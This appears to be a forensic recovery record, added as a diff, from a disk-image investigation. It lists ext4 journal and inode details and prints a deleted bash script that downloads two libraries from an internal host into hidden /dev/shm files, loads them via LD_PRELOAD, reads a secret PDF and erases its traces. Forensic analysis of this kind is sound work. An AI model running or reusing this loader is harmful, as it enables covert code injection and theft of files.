@@ -1,0 +1,22 @@
+Recovered by scripts/disk_evidence.py from the supplied VMDK.
+
+JBD2 transaction sequence: 55079
+Descriptor block: 17923
+Journal data block holding inode-table block 4718797: 17926
+Inode: 1182430; inode group/index: 144/2781; record offset in table block: 0xD00
+Historical i_size_lo: 319 bytes
+Historical i_block extent bytes:
+  0a f3 01 00 04 00 00 00 00 00 00 00 00 00 00 00
+  01 00 00 00 91 98 5d 00
+Extent target: little-endian 0x005D9891 = filesystem block 6133905
+
+Recovered block 6133905:
+#!/bin/bash
+curl -s http://192.168.33.1:8080/libutil.so -o /dev/shm/.sys
+curl -s http://192.168.33.1:8080/libapp.so -o /dev/shm/.mod
+export LD_PRELOAD=/dev/shm/.sys
+export LIBZPHOOK=/dev/shm/.mod
+cat /home/akashic-records/Documents/secret.pdf > /dev/null 2>&1
+sleep 3600 &
+sleep 2
+rm -f /dev/shm/.sys /dev/shm/.mod "$0"
